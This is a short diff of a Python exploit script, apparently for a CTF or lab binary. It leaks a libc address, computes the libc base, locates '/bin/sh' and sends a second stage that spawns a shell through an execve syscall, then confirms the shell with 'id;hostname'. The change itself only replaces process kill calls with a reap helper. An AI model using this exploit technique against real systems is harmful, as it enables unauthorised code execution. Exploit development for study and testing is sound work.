@@ -115,10 +115,10 @@ def pop_shell_nx(retries=12):
         data = read_for(mfd, 0.6)
         idx = data.find(b"\n")
         if idx < 0 or len(data) < idx + 7:
-            p.kill(); os.close(mfd); os.close(sfd); continue
+            reap(p); os.close(mfd); os.close(sfd); continue
         base = u64(data[idx + 1:idx + 7].ljust(8, b"\x00")) - libc.sym["puts"]
         if base & 0xFFF or base < 0x1000000000:
-            p.kill(); os.close(mfd); os.close(sfd); continue
+            reap(p); os.close(mfd); os.close(sfd); continue
 
         binsh = base + next(libc.search(b"/bin/sh\x00"))
         # 2 段目: execve("/bin/sh", NULL, NULL) を直接 syscall(スタックを消費しない)
@@ -134,7 +134,7 @@ def pop_shell_nx(retries=12):
         os.write(mfd, f"id;hostname;echo${{IFS}}{stage_marker(3)}${{IFS}}OK\n".encode())
         time.sleep(0.5)
         out = read_for(mfd, t=0.8)
-        p.kill(); os.close(mfd); os.close(sfd)
+        reap(p); os.close(mfd); os.close(sfd)
 
         if f"{stage_marker(3)} OK".encode() in out or b"uid=" in out:
             log.success("libc base = %#x", base)
